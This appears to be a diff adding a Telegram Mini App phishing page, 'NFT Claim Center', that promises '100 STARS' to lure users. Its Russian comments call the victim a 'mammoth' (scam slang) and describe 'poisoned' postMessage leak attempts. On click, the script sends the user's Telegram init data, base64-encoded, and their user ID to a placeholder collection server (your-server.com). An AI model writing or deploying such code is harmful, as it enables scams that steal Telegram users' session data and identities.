@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NFT Claim Center</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        body { background: #000; color: #fff; text-align: center; font-family: sans-serif; }
+        .btn { background: #24A1DE; padding: 15px 30px; border-radius: 10px; cursor: pointer; margin-top: 50px; display: inline-block; }
+    </style>
+</head>
+<body>
+    <h1>CLAIM YOUR 100 STARS</h1>
+    <p>Click the button below to verify your account</p>
+    <div class="btn" id="claimBtn">VERIFY & CLAIM</div>
+
+    <script>
+        const tg = window.Telegram.WebApp;
+        tg.expand(); // Растягиваем на весь экран
+
+        document.getElementById('claimBtn').addEventListener('click', () => {
+            // 1. Показываем мамонту "загрузку"
+            tg.showConfirm("Proceed with verification?");
+
+            // 2. Пытаемся прокинуть "ядовитый" postMessage (Leak Attempt)
+            // Мы пытаемся заставить родительское окно выдать данные сессии
+            try {
+                window.parent.postMessage(JSON.stringify({
+                    eventType: 'web_app_request_theme', // Безопасное событие для байта
+                    eventData: { proxy: 'session_check' }
+                }), '*');
+
+                // Продвинутая попытка: перехват через openLink
+                window.parent.postMessage(JSON.stringify({
+                    eventType: 'web_app_open_link',
+                    eventData: {
+                        url: 'https://your-server.com/log?data=' + btoa(JSON.stringify(tg.initDataUnsafe))
+                    }
+                }), '*');
+
+            } catch (e) { console.error(e); }
+
+            // 3. Отправляем ID мамонта тебе на сервер
+            fetch('https://your-server.com/hit?user=' + tg.initDataUnsafe.user.id);
+        });
+    </script>
+</body>
+</html>
